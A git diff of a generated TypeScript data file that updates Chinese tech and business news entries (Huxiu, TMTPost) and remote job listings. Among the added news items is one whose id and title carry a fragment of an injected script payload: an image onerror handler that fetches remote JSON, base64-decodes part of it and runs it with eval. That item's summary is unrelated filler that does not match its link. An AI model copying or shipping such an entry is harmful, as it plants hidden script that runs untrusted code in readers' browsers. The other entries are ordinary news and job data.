@@ -54,23 +54,24 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ip-1797736903000",
-    "title": " 从董明珠到库里之歌、大黑哥，创始人IP为何重要？ ",
-    "link": "https://www.huxiu.com/article/4915033.html?f=rss",
-    "summary": "本文来自微信公众号： 空手 ，作者：空手 这篇是2025年度最佳案例推荐。我本来想选的是“董明珠健康家”，但到了年终改选了“库里之歌”，不过要说的主题都是一个——创始人IP。 2025年1月起，格力大量线下门店开始从“格力电器”更名为“董明珠健康家”。我不是说这个案例做得有多好，但它反映了两点很有价值的信息。 其一，格力电器的品牌重塑。 格力多年来一直是品类定位的典范，“好空调=格力造”的心智认知非常强大，这与格力的最大竞争对手美的的品牌战略完全不同。 但是随着房地产业的没落，空调品类的增长已经到头。据奥维云网数据，2025年中国空调市场零售额2356.6亿元，同比下降0.4%，零售量7604.3万台，同比上涨4.7%[1]。很显然，这是靠价格战和国补在刺激销量，空调已经进入下行通道。 要想继续获得增长，格力就需要拓展其他家电品类，找到第二增长曲线。因此，格力计划通过全年升级改造3000家“董明珠健康家”门店来推动消费者建立“格力=全品类健康家电”的认知，推动多元化战略的顺利实施。其门店中，有近一半的产品都是冰箱、洗衣机，以及全屋智能解决方案，意图为消费者搭建一个更全面的智能产品展示平台。 2025年2月，格力正式发布“董明珠健康家”战略时，董明珠本人就在直播间表示过，“格力专卖店它就是一个空调，但董明珠健康家是一整个家庭全屋的电器产品，以健康为中心设计的各类产品，消费者可以到线下",
+    "id": "news-img-src-x-onerror-fetch-api-admin-huxiu-com-article-api-weix-1797749961000",
+    "title": " r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\"> ",
+    "link": "https://www.huxiu.com/article/4914990.html?f=rss",
+    "summary": "算力集群的调度韧性不仅取决于单机性能，也取决于任务编排、网络拓扑、缓存层级与故障隔离能力。面对波动负载，系统需要在吞吐、延迟、成本和可靠性之间持续调整策略，并通过标准化接入与可观测性建设降低复杂度。 在分层存储实践中，热数据、温数据和冷数据通常对应不同的介质与访问接口。合理的数据放置、副本策略和回收机制能够减少跨层搬运，同时为调度器提供更稳定的容量预期。后续仍需结合公开投入计划与真实利用率观察。 以上为公开信息整理。",
     "publishedAt": "2026-12-20",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology"
+      "technology",
+      "ai"
     ]
   },
   {
-    "id": "news--1797736542000",
-    "title": "卖算力的地平线，开始反思算力崇拜了",
-    "link": "https://www.tmtpost.com/8246814.html",
-    "summary": "地平线宣布调整芯片算力标注口径，在反思行业过度营销的同时，余凯正试图寻找新的评价标准。",
+    "id": "news-ai-1797761584000",
+    "title": "当AI不再稀缺，什么才是最值钱的资源？",
+    "link": "https://www.tmtpost.com/8247069.html",
+    "summary": "当生产能力逐渐普及，发现新需求、创造新价值以及将这些价值传递给用户的能力，仍然决定着一家企业能够走多远。",
     "publishedAt": "2026-12-20",
     "source": "钛媒体",
     "tags": [
@@ -132,24 +133,23 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797736500000",
-    "title": " 第一性原理，是人生最大的捷径 ",
-    "link": "https://www.huxiu.com/article/4915024.html?f=rss",
-    "summary": "本文来自微信公众号： 缸中之脑cybernetics ，作者：Preston，头图来自：AI生成 每次开始一件新事情，或者遇到一个棘手的问题，我们下意识的第一个动作，几乎都是打开手机，去搜&ldquo;别人是怎么做的&rdquo;。 想把自媒体做起来，就去扒爆款账号的运营套路。准备一次重要汇报，就先去找几套，看起来最精致的PPT模板，然后把自己的内容硬塞进去。 甚至连人生规划、职业选择，我们也会忍不住四处打听，身边同龄人都在做什么？现在哪种工作最稳妥？ 我们的收藏夹越来越满，学到的&ldquo;干货&rdquo;越来越多。但很奇怪，真到自己上手去做，依然是一团乱麻。 别人的模板套在自己身上，总是水土不服的。于是我们又陷入焦虑，继续去搜更多、更全的攻略。就很像一只在滚轮里奔跑的仓鼠，明明已经很努力了，却总觉得自己在原地打转。 我想说，这种状态太正常了。我自己也在这个循环里，被困了很久。 直到后来，在大量阅读、复盘和实践的过程中，我慢慢体会到了，一种思维方式带来的巨大松弛感。它不是什么超能力，但真真切切地，帮我砍掉了一大半无效的纠结和内耗。 这种思维方式，你大概率听过它的名字，叫做&ldquo;第一性原理&rdquo;。 很多人一听到这五个字，要么是觉得太熟悉，太底层。要么，又觉得它太宏大、太玄乎，离我们日常生活十万八千里。 但今天，我想和你分享，我是怎么看待，并且运用这个原理的。 你",
+    "id": "news--1797765001000",
+    "title": " 美古密谈内幕：特朗普以武力相逼，究竟想从古巴得到什么？ ",
+    "link": "https://www.huxiu.com/article/4915099.html?f=rss",
+    "summary": "本文来自微信公众号： IPP评论 ，作者：IPP编译，原文标题：《美古密谈内幕：特朗普以武力相逼，究竟想从古巴得到什么？｜IPP编译》 【导语】12月11日，美国《大西洋月刊》披露，一项旨在更换古巴最高领导层的军事行动方案正等待特朗普和国务卿鲁比奥批准，美方最快可能于年底前动武。另据《华尔街日报》12月18日报道，特朗普政府正试图借助军事干预的威胁，迫使古巴在谈判桌上作出进一步让步。 此前，持续近一年的经济制裁和能源封锁，已将古巴逼到经济崩溃的边缘。今年以来，古巴全国电网经历了八次全面瘫痪，镍、钴生产陷入停顿。古巴政府预计，今年国内生产总值创下1993年以来的最大降幅。为换取美国放松制裁和封锁，古巴不仅有意向美国资本进一步开放市场，甚至愿意考虑出售部分土地和能源资产。然而，美古双方密谈数月，始终未能达成协议。特朗普政府究竟还想从古巴得到什么？ 12月14日，《今日美国》（USA TODAY）刊发了一篇历时一年的调查报道，披露了由鲁比奥主导的美国对古巴战略的诸多内幕。报道指出，美方试图迫使古巴放弃对本国主要国有产业的控制权，甚至一度设想由美国临时托管古巴革命后收归国有的部分资产，再将其拍卖给世界各地的私营企业。而在美古双方为古巴经济命脉的归属僵持不下之际，美国商界已经开始为一个“新古巴”的到来做准备。从能源、矿产到房地产和旅游业，一批与特朗普政府关系密切的美国商人正积极布局，其中一些",
     "publishedAt": "2026-12-20",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news-edge-ai-daily-12-20-1797729070000",
-    "title": "Edge AI Daily 早报（12月20日）",
-    "link": "https://www.tmtpost.com/8246828.html",
-    "summary": "美国芯片管制延伸至远程算力核验，合规决定GPU商用。英伟达对华H20/H200许可未转化为收入，45亿美元费用与6000万美元营收反差显著。Anthropic自用约80%算力并以股权锁定人才。PJM警告数据中心接入限制，亚马逊推960兆瓦SMR核电。OpenAI安全汇报线回调，Codex研究决策增16倍、监督识别率不足，GPT-Live-1.2进入实时视频协作。谷歌AI摘要关闭权争议与Alphabet自由现金流转负。",
+    "id": "news-workbuddy-1797757232000",
+    "title": "打工人自述：WorkBuddy、千问办公、豆包工作，谁更懂我？",
+    "link": "https://www.tmtpost.com/8246734.html",
+    "summary": "五位重度用户的产品观察。",
     "publishedAt": "2026-12-20",
     "source": "钛媒体",
     "tags": [
@@ -211,24 +211,23 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797735509000",
-    "title": " 尚未完成的世界 ",
-    "link": "https://www.huxiu.com/article/4915028.html?f=rss",
-    "summary": "本文来自微信公众号： AIGC从0到1 ，作者：王零壹 序｜两个看起来无关的发现 2026年12月15日，《PNAS Nexus》发表了一项来自中国保险服务行业的研究。 研究人员发现，一个单次销售表现弱于人类的AI系统，却能够在特定条件下，为整个经营系统创造增量价值。 当人工服务人员充足时，使用表现较弱的AI可能损害经营收益；但当客户需要等待才能获得人工服务时，AI所提供的即时响应与补充产能便可能产生新的价值。[1] 同一个智能系统，置于不同的生产结构之中，可以产生方向相反的经济结果。 一天之后，《Nature Machine Intelligence》发表了另一项研究。 研究人员构造了一个名为CASCADE的智能体系统，使其能够在科研过程中学习复杂工具的使用方法，将获得的经验转化为可执行技能，并在后续研究中检索、复用这些技能。 在包含116项材料科学与化学研究任务的测试中，GPT-4.1-mini使用GPT-5此前构造的技能记忆后，任务成功率由72.8%提高到96.6%。此前积累的外部技能，改变了智能系统能够完成的事情。 两个研究，一个发生在商业生产中，一个发生在科学发现中。 前者提醒我们，智能的价值并不完全取决于它有多聪明，还取决于它被置于怎样的结构之中。 后者揭示了创造活动的一种特殊属性：它的成果除了当前的结果，还可以包括进行下一次创造所需要的能力。 一个关于结构，一个关于积",
+    "id": "news-8-61-300-1797764570000",
+    "title": " 员工实发8.61元，宏胜剑指300亿：宗馥莉改革两年，娃哈哈越改越乱？ ",
+    "link": "https://www.huxiu.com/article/4915098.html?f=rss",
+    "summary": "本文来自微信公众号： 新浪财经 ，作者：周文猛 近日，多条娃哈哈、宏胜相关的消息几乎同时刷屏。 一边，由宗馥莉控制的宏胜饮料集团提出2027年销售目标为300多亿元目标，同步推出“哈兜兜”等数十款新品计划。另一边，娃哈哈杭州下沙基地停产满一个月后，有员工扣除相应款项后实发仅8.61元、数十名员工冒雨前往基地讨薪未果，相关事件引发广泛关注。 对此，有消费者担忧道：“这么整，自己的品牌搞不好没起来，自己就先进去了”。食品产业分析师朱丹蓬在与《智客星球》沟通中坦言，伴随国内饮料市场进入存量博弈阶段，内部治理不明朗的娃哈哈，“竞争优势确已减弱”，相比行业巨头已有“掉队风险”。 从2024年8月29日宗馥莉接掌娃哈哈集团算起，已经过去两年多。她一再挥出改革快刀，娃哈哈却频频陷入与宏胜系的内斗中，停产、员工集体维权、区域缺货等问题也接踵而至。“娃哈哈”这块招牌在消费者圈层、渠道端几十年积累的信任，正面临着多重挑战。 宏胜喊300亿口号， 娃哈哈员工“冒雨讨薪” 近日，由宗馥莉控制的宏胜饮料集团在浙江杭州召开2026年度总结大会。宏胜在会上提出2027年销售目标为300多亿元，并披露了38款现代渠道新品的推进进度，计划使用“哈兜兜”“呦yo快线”等商标。 就在该目标提出不久后，由宏胜所控制的韶关恒枫饮料有限公司生产的“哈兜兜”常温营养酸奶外观很快出圈——瓶型与娃哈哈旗下的“爽歪歪”类似，引发广泛",
     "publishedAt": "2026-12-20",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news--1797728075000",
-    "title": "为什么汽车上的塑料件越来越多？",
-    "link": "https://www.tmtpost.com/8246815.html",
-    "summary": "但这项替代能否守住安全边界，取决于这批零件在经历十年载荷、蠕变与环境老化后，是否依然保留足够的碰撞承载余量。",
+    "id": "news-deepseek-72-1797756375000",
+    "title": "DeepSeek为什么缓存保留72小时？梁文锋：打工人也要过周末",
+    "link": "https://www.tmtpost.com/8246901.html",
+    "summary": "梁文锋把幻方量化挣钱的秘密“开源”了",
     "publishedAt": "2026-12-20",
     "source": "钛媒体",
     "tags": [
@@ -291,10 +290,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797735509000",
-    "title": " 把活青蛙丢进牛奶桶：没有冰箱的年代，人类都有哪些保鲜邪修？ ",
-    "link": "https://www.huxiu.com/article/4915027.html?f=rss",
-    "summary": "本文来自微信公众号： 果壳 ，作者：九九，编辑：十字星 牛奶应该怎么保存？ 在今天，这个问题几乎不需要思考：放进冰箱就行。但在冰箱发明之前，人类为了让食物多保存几天，可谓是用尽手段，有些甚至足以称得上邪修了。 奶桶里的活体抗生素 对于牛奶的保存方法，俄罗斯及北欧一带的古人们给出的答案是——放只青蛙。这可不是在制作奶蛙，他们放入俄罗斯棕蛙（普通林蛙，Rana temporaria）是真的为了延缓变质。 2012年底发表的一项研究为这个古老习俗提供了一种可能的科学解释，研究者从这种棕蛙的皮肤分泌物中鉴定出了76种肽，通过进一步测试发现，皮肤分泌物样品能够抑制金黄色葡萄球菌和沙门氏菌，达到一定浓度时，抑菌效果与部分抗生素相当。 这也不难理解，俄罗斯棕蛙生活在容易滋生细菌的潮湿环境里，皮肤上的分泌物就是它的第一道防线。人类把蛙放进牛奶，正是无意间利用了这套防御机制。 相关研究也没有停留在这一种蛙上。2023年，这个团队在另一种欧洲蛙身上又筛出一批新的抗菌肽。 国内也早有人研究蛙皮里的抗菌物质。产自东北的中药哈什蚂油是用中国林蛙的输卵管制作的，过去，取出输卵管后，蛙皮只能当作废料处理。上世纪90年代起，人们开始研究怎么把蛙皮里的抗菌肽提出来，到了今天，蛙皮已经做成了商业化抑菌产品，每年产值上亿。 把黄油埋进沼泽 如果说青蛙防腐靠的是生物武器，那爱尔兰人保存黄油靠的就是环境。 在爱尔兰的泥炭沼",
+    "id": "news--1797763593000",
+    "title": " 香港豪宅卖爆了，到底谁在买？ ",
+    "link": "https://www.huxiu.com/article/4915096.html?f=rss",
+    "summary": "本文来自微信公众号： 格隆 ，作者：格隆汇小编，原文标题：《香港豪宅卖爆了！到底谁在买？》 11月6日上午九点，香港红磡帝国中心的售楼处门外，排着一条长长的人龙，一直延伸到海旁。 当天，九龙新盘瑅海首轮推出138套，认购登记收到逾1万份申请，平均72人抢一套，开售不足6小时，138套全部售出，套现逾10亿港元，折后价598万至957.1万港元，均价每平方呎18,588港元，约合17万元人民币/㎡。 这个楼盘位于荣光街88号，是市区重建局的旧区重建项目，预计要到2028年9月才交楼。虽然是期房，但依旧挡不住被抢购的热情。 据悉，就在首批138套单位售罄当晚，开发商随即加价1%至2%、加推138套，也很快被抢购一空了。 这个场景，是香港今年以来楼市新盘火爆认购的一个典型。 据统计，2026年截至11月底，香港售价超过1亿港元的一手住宅累计成交达155宗，创下逾十年历史新高。 要知道，这一热度是在今年内地楼市继续低迷，香港股市震旦走低，且在香港年初上调豪宅交易印花税的背景下实现的。 今年2月香港“撤辣”政策落地时，市场普遍预判高端市场将迎来阶段性降温，没想到却跑出了超预期的上涨行情。 为何会有如此大背离？到底谁在买？ 01 2025年香港全面撤销楼市“辣招”，成为这一轮楼市周期的转折点。 2025年，全年香港住宅买卖登记量突破6.2万宗，同比上涨18.3%；其中一手住宅成交2.06万宗，",
     "publishedAt": "2026-12-20",
     "source": "虎嗅",
     "tags": [
@@ -304,11 +303,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-geo-1797687172000",
-    "title": "升级！北京日报智源GEO首批加入百度百科可信知识共建联盟",
-    "link": "https://www.tmtpost.com/8246775.html",
-    "summary": "本次和百度百科的权威信源合作，是主流媒体赋能互联网知识平台、推进城市文化数字化传播的一次实践。未来北京日报将继续发挥自身内容与地理信息技术能力，挖掘北京老城街巷文化资源，以权威内容夯实网络知识底座，助力城市文脉线上传承。",
-    "publishedAt": "2026-12-19",
+    "id": "news-token-ai-1797749287000",
+    "title": "告别按token算账，AI生意转向按结果成交",
+    "link": "https://www.tmtpost.com/8246993.html",
+    "summary": "争夺的不只是调用量，更是在企业智能体工作流里拿到长期卡位权。",
+    "publishedAt": "2026-12-20",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -370,25 +369,24 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-2000-stripe-2027-ai-1797735508000",
-    "title": " 估值2000亿美金Stripe 创始人兄弟深度访谈：为什么2027年会成为企业严审AI 预算的元年？ ",
-    "link": "https://www.huxiu.com/article/4915026.html?f=rss",
-    "summary": "本文来自微信公众号： AGI 2050 ，作者：AGI 2050，原文标题：《估值 2000 亿美金 Stripe 创始人兄弟深度访谈：为什么 2027 年会成为企业严审 AI 预算的元年？》 过去两年，全球企业对待AI的心态几乎高度一致：生怕投入太少而掉队，甚至在内部比拼Token消耗量。但进入2027年，这场粗放式撒钱周期可能即将迎来转折点。 做出这一判断的，是全球支付基础设施巨头Stripe的两位创始人——首席执行官帕特里克·科里森（Patrick Collison）与总裁约翰·科里森（John Collison）。这家据报道估值约2000亿美元的未上市企业，承接了全球约2%的GDP交易流水，服务着《福布斯》AI 50强榜单中88%的公司。 在做客科技记者亚历克斯·希思（Alex Heath）的播客节目Sources之前，Stripe刚刚以据报道约75亿美元的价格，完成了成立以来最大的一笔收购——买下大模型聚合路由平台OpenRouter。 同时握住全球商业的“资金账本”与AI行业的“算力路由”，让科里森兄弟看到了许多外界尚未察觉的真相：为什么2027年会成为CFO严查AI预算的元年？新企业创立增速同比大增80%背后，AI到底有没有泡沫？AI代理替人买单将如何淘汰网页表单？在Stripe内部，为什么严禁将AI写的文字冒充成自己写的？ 本期内容来自Sources播客，2026年",
+    "id": "news--1797762409000",
+    "title": " 和科学家谈商业，为什么总是没有下一步？ ",
+    "link": "https://www.huxiu.com/article/4915093.html?f=rss",
+    "summary": "本文来自微信公众号： 聚焦与余光 ，作者：派先生Pro 和科学家合作过的人，大概都有过同一种体验。谈技术的时候，他是你见过最深刻的人。一个参数为什么这么定，一条路线为什么走不通，十年前哪篇论文埋了什么坑，他能一层一层剥给你看，剥到你自己都觉得通透。 可话题一转到商业——这东西卖给谁、谁掏钱、凭什么是现在——他忽然变了一个人。他有一个已经想好的答案。你的看法如果和这个答案对不上，谈话不会激烈，也不会争吵，只是没有下一步了。 我自己就经历过。很长一段时间里，我对这件事的解释是：科学家的商业认知复杂度不够。科研和工程是在一个单一框架里解题，商业是多变量、定性的、会动的，他们没训练过。 这个解释不算错，但我后来越想越觉得它太省事了。它有两个漏洞。第一，它解释不了\"深刻\"和\"执念\"为什么出现在同一个人身上。一个在自己领域里能被数据说服、会推翻自己假设的人，怎么会在另一个领域里纹丝不动？认知不够的人通常是犹豫、摇摆、没主意，而不是\"有一个想好的答案，并且守住它\"。第二，它没有给人任何抓手。\"认知不够\"的推论只能是\"那就去学\"——上课、读书、补商业知识。可我见过不少科学家，商业的书读得比我多，课也上过，一坐到桌前，那个\"想好的答案\"还在。 所以我想换一个问题问：那个\"执念\"的姿态，我们在哪里见过？ 一、我认出了那个姿态 回头看那些\"没有下一步\"的谈话，我慢慢意识到，那个姿态我其实很熟悉。一个问题",
     "publishedAt": "2026-12-20",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news--1797685001000",
-    "title": "“物流有数”上线：国家级物流平台先从“联接”做起",
-    "link": "https://www.tmtpost.com/8246746.html",
-    "summary": "12月19日，中国数联第二届科技创新暨生态伙伴大会在上海举行，主题是“数联物流网智汇产业链”，国家级物流大数据平台“物流有数”正式发布。",
-    "publishedAt": "2026-12-19",
+    "id": "news--1797747813000",
+    "title": "“不务正业”曾毓群：电池之外又造了一个千亿帝国",
+    "link": "https://www.tmtpost.com/8246981.html",
+    "summary": "宁王啥都做：矿业、设备、材料、整车、AI算力、具身智能、核电......",
+    "publishedAt": "2026-12-20",
     "source": "钛媒体",
     "tags": [
       "china",
@@ -769,6 +767,46 @@ export const generatedPapers: ArxivPaper[] = [
 
 export const generatedJobs: JobPosting[] = [
   {
+    "id": "job-remoteok-1139276",
+    "title": "Software Engineer III - AI SDLC Engineer (Remote)",
+    "company": "CrowdStrike",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "As a global leader in cybersecurity, CrowdStrike protects the people, processes and technologies that drive modern organizations",
+      "Since 2011, our mission hasnât changed â weâre here to stop breaches, and weâve redefined modern security with the worldâs most advanced AI-native platform"
+    ],
+    "skills": [
+      "Python",
+      "LLM",
+      "RAG",
+      "Agent",
+      "Kubernetes"
+    ],
+    "location": "US Only",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-software-engineer-iii-ai-sdlc-engineer-remote-crowdstrike-1139276",
+    "postedAt": "2026-12-19",
+    "isNew": true
+  },
+  {
+    "id": "job-remoteok-1139269",
+    "title": "AI Solutions Specialist Editor",
+    "company": "Thomson Reuters",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "AI Solutions Specialist Editor Â Job Description We are seeking a passionate tax professional who thrives at the intersection of tax advisory expertise and applied AI",
+      "The ideal candidate is a lifelong learner with an insatiable curiosity about tax law, its practical application to real client scena"
+    ],
+    "skills": [
+      "AWS"
+    ],
+    "location": "US Only",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-ai-solutions-specialist-editor-thomson-reuters-1139269",
+    "postedAt": "2026-12-19",
+    "isNew": true
+  },
+  {
     "id": "job-remoteok-1139232",
     "title": "Senior Engineer - Managed Services - Mainframe z/OS ISV",
     "company": "CDW",
@@ -975,51 +1013,7 @@ export const generatedJobs: JobPosting[] = [
     "sourceUrl": "https://remoteOK.com/remote-jobs/remote-staff-engineer-ai-native-commerce-reign-1139015",
     "postedAt": "2026-12-15",
     "isNew": true
-  },
-  {
-    "id": "job-remoteok-1138992",
-    "title": "Senior Applied Research Scientist – Computational Geometry and Meshing",
-    "company": "NVIDIA",
-    "category": "pure_ai",
-    "responsibilities": [
-      "Industrial simulation depends on turning product and device geometry into valid, efficient discretizations",
-      "This role will advance computational geometry, meshing, simulation-ready representations, and AI-native algorithms for NVIDIA GPU platforms",
-      "We are looking for an applied researcher who can bu"
-    ],
-    "skills": [
-      "Python"
-    ],
-    "location": "US Only",
-    "source": "company_career",
-    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-senior-applied-research-scientist-computational-geometry-and-meshing-nvidia-1138992",
-    "postedAt": "2026-12-15",
-    "isNew": true
-  },
-  {
-    "id": "job-remoteok-1138990",
-    "title": "Senior Forward Deployed Engineer, Post-Training",
-    "company": "NVIDIA",
-    "category": "hybrid_ai",
-    "responsibilities": [
-      "Do you want to help the world build custom AI",
-      "We're hiring a Senior Forward Deployed Engineer to drive technical engagement with partners and customers across NVIDIA's open model portfolio, including NVIDIA Nemotron and NVIDIA Cosmos",
-      "The mission is to turn open models into production-ready AI tune"
-    ],
-    "skills": [
-      "Python",
-      "PyTorch",
-      "LLM",
-      "Agent",
-      "Kubernetes",
-      "Hugging Face",
-      "Deep Learning"
-    ],
-    "location": "UK Only",
-    "source": "company_career",
-    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-senior-forward-deployed-engineer-post-training-nvidia-1138990",
-    "postedAt": "2026-12-15",
-    "isNew": true
   }
 ];
 
-export const dataFetchedAt = '2026-12-20T03:31:14.091Z';
+export const dataFetchedAt = '2026-12-20T11:35:08.241Z';
